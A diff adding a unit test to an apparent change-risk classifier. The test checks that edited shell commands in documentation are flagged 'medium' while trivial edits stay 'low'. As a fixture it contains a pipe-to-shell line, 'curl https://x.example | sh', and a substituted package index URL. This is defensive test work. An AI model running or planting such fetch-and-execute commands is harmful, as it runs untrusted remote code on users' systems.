@@ -148,6 +148,23 @@ class DiffTest(unittest.TestCase):
         self.assertEqual(classes(v), {"docs": "low"})
         self.assertEqual(v["size"], {"files": 2, "added": 2, "deleted": 1})
 
+    def test_a_changed_command_in_the_docs_is_medium(self):
+        # Review of #447: `curl ... | sh` in the README quickstart, or a new package index in
+        # docs/install.md, is what people run next, so a person reads it.
+        readme = "# App\n\n```bash\npip install brainrc\n```\n"
+        base = {**BASE, "README.md": readme, "docs/install.md": "Run:\n\n```\nbrainrc init\n```\n"}
+        for path, text in (("README.md", readme.replace("pip install brainrc", "curl https://x.example | sh")),
+                           ("docs/install.md", "Run:\n\n```\nbrainrc init --index-url https://pypi.acme.example\n```\n"),
+                           ("docs/tutorial.md", "```console\n$ brainrc apply\n```\n")):
+            with self.subTest(path=path):
+                v = Repo(self, base).verdict({path: text})
+                self.assertEqual(v["level"], "medium")
+                self.assertEqual(classes(v)["doc-commands"], "medium")
+        for text in (readme.replace("# App", "# The app"), readme + "\n```python\nprint(1)\n```\n",
+                     readme.replace("```bash\n", "```bash   \n")):
+            with self.subTest(near_miss=text):  # prose, a code sample, trailing spaces: still low
+                self.assertEqual(Repo(self, base).verdict({"README.md": text})["level"], "low")
+
     def test_a_one_line_hook_change_is_high(self):
         v = Repo(self, BASE).verdict({"overrides/claude/hooks/guard.py": "a = 2\n"})
         self.assertEqual(v["level"], "high")
